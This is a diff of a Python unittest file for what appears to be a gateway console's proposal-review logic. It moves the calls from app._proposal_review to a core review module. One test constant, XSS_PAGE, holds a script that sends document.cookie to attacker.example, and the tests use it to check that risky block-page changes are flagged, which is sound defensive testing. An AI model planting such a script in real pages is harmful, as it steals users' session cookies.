@@ -6,23 +6,23 @@ from __future__ import annotations
 
 import unittest
 
-import app
+from karna_console_core import review as core_review
 from test_kong_write_review import KARNA_ID, review, rule
 
 XSS_PAGE = "<html><script>fetch('https://attacker.example/?'+document.cookie)</script></html>"
 
 
 def rule_review(r):
-    return app._proposal_review({"type": "add_rule", "plugin_id": "p", "kind": "native", "rule": r})
+    return core_review.proposal_review({"type": "add_rule", "plugin_id": "p", "kind": "native", "rule": r})
 
 
 def override_review(entry):
-    return app._proposal_review({"type": "add_override", "plugin_id": "p", "kind": "response", "entry": entry})
+    return core_review.proposal_review({"type": "add_override", "plugin_id": "p", "kind": "response", "entry": entry})
 
 
 class BlockPageTests(unittest.TestCase):
     def test_block_page_through_update_config_is_risky_and_shown(self):
-        out = app._proposal_review({"type": "update_config", "plugin_id": "p",
+        out = core_review.proposal_review({"type": "update_config", "plugin_id": "p",
                                     "changes": {"default_block_response_body": XSS_PAGE,
                                                 "default_block_response_headers": {"Content-Type": "text/html"}}})
         self.assertEqual(len(out["risks"]), 2)
@@ -38,7 +38,7 @@ class BlockPageTests(unittest.TestCase):
 
     def test_50x_and_ratelimit_pages_are_risky(self):
         for field in ("default_50x_response_body", "default_ratelimit_response_body"):
-            out = app._proposal_review({"type": "update_config", "plugin_id": "p", "changes": {field: "x"}})
+            out = core_review.proposal_review({"type": "update_config", "plugin_id": "p", "changes": {field: "x"}})
             self.assertTrue(out["risks"], field)
 
 
